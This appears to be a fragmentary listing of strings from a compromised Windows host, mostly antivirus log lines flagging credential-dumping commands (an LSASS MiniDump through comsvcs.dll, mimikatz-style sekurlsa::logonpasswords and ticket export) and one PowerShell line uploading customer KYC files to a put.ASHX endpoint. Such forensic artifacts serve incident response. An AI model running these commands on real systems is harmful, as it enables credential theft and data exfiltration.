+      1 Add-Content): name="Value"; value="2026-12-07T02:21:25.575Z	ws02	a.berg	open-text	\\fs01\Treasury\Settlements\SETTLE-20261206-2115.csv"
+      1 adamntds.dit
+      1 A5-12CC7B99115
+      1 99911B47-
+      1 99116689-3d9a-42fb-bf14-201c28ef1463
+      1 9911-4150
+      1 &{99111926-42DB-46C7-844A-EB5F29E0F981}
+      1 9911-037ec5fd0c
+      1 960-B109-47E3-8BFC-D991186
+      1 8ac88809911fbe6
+      1 859911~1.GZ0
+      1 7/put.ASHX?p
+      1 7f99598f-b2c1-4371-9911-63dee13b9eb1
+      1 7d5d3a67-8009-45eb-9911-67f0a15508a6
+      1 &{798458BD-688B-461A-A3C6-918CD19911AB}
+      1 77777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      1 640199111b
+      1 561dfb8f-e3b9-4057-80d9-099588f99113
+      1 4\\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv
+      1 4\\fs01\TreasuryL
+      1 412044da-ff7e-484a-8c35-f77371025093
+      1 364329911-
+      1 &{26217F58-F996-4650-B050-65C736F29911}
+      1 234820 from 134410704199114670 to 134410704199999999 with size limit of 4194304 bytes
+      1 22|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|1046|2070|1048|1049|7194|12314|10266|6170|11290|9242|1051|11274|16394|13322|9226|5130|7178|12298|17418|4106|18442|2
+      1 2099116022
+      1 2026-12-06T23:25:46.679 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\system32\cmd.exe C:\Windows\system32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:25:46.657 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\system32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:21:35.448 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:21:33.418 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:21:27.286 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:19:04.538 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\System32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:19:02.442 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\System32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:19:00.369 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\System32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:18:54.137 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\System32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T23:16:04.791 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(cmd.exe /c rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:30:00.104 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\system32\cmd.exe C:\Windows\system32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:30:00.086 Engine:command line reported as threat: C:\Windows\System32\cmd.exe(C:\Windows\system32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:28:42.995 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\System32\rundll32.exe C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:28:42.979 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:25:46.349 ProcessImageName: powershell.exe, Pid: 7232, TotalTime: 4037, Count: 309, MaxTime: 156, MaxTimeFile: \Device\HarddiskVolume4\Temp\mk.exe, EstimatedImpact: 19%
+      1 2026-12-06T22:25:46.349 ProcessImageName: powershell.exe, Pid: 5856, TotalTime: 663, Count: 34, MaxTime: 140, MaxTimeFile: \Device\HarddiskVolume4\Temp\mk.exe, EstimatedImpact: 13%
+      1 2026-12-06T22:21:04.877 ProcessImageName: powershell.exe, Pid: 7232, TotalTime: 4037, Count: 309, MaxTime: 156, MaxTimeFile: \Device\HarddiskVolume4\Temp\mk.exe, EstimatedImpact: 19%
+      1 2026-12-06T22:21:04.877 ProcessImageName: powershell.exe, Pid: 5880, TotalTime: 278, Count: 7, MaxTime: 218, MaxTimeFile: \Device\HarddiskVolume4\Temp\mk.exe, EstimatedImpact: 0%
+      1 2026-12-06T22:21:04.877 ProcessImageName: powershell.exe, Pid: 5856, TotalTime: 663, Count: 34, MaxTime: 140, MaxTimeFile: \Device\HarddiskVolume4\Temp\mk.exe, EstimatedImpact: 13%
+      1 2026-12-06T22:13:36.728 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\system32\rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:13:36.694 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\system32\rundll32.exe C:\Windows\system32\rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:13:36.678 Engine:command line reported as threat: C:\Windows\System32\rundll32.exe(C:\Windows\system32\rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full)
+      1 2026-12-06T22:12:19.909 Engine:command line reported as lowfi: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::cloudap exit)
+      1 2026-12-06T22:12:04.816 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:12:04.802 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:59.794 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:59.786 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:54.772 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:44.720 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:44.712 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:34.660 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:29.654 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:29.646 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:19.611 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:11:19.597 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 2026-12-06T22:10:14.286 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:10:14.280 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:10:09.264 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:10:09.255 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:49.169 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:49.163 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:44.136 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:44.124 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:24.051 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:24.043 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
+      1 2026-12-06T22:09:19.012 Engine:command line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::logonpasswords exit)
